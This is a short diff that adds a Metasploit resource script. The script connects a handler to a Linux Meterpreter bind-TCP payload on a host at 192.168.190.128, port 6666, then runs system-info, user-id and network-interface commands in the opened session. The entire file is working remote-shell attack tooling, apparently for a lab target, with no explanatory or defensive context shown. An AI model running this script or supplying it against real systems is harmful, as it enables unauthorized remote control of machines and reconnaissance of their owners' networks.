@@ -1,0 +1,16 @@
+# Connect to bind Meterpreter on target
+use exploit/multi/handler
+set PAYLOAD linux/x86/meterpreter/bind_tcp
+set RHOST 192.168.190.128
+set LPORT 6666
+run -j
+
+sleep 5
+sessions -l
+
+# Interact with session 1
+sessions -i 1 -C "sysinfo"
+sessions -i 1 -C "getuid"
+sessions -i 1 -C "ifconfig"
+
+exit -y
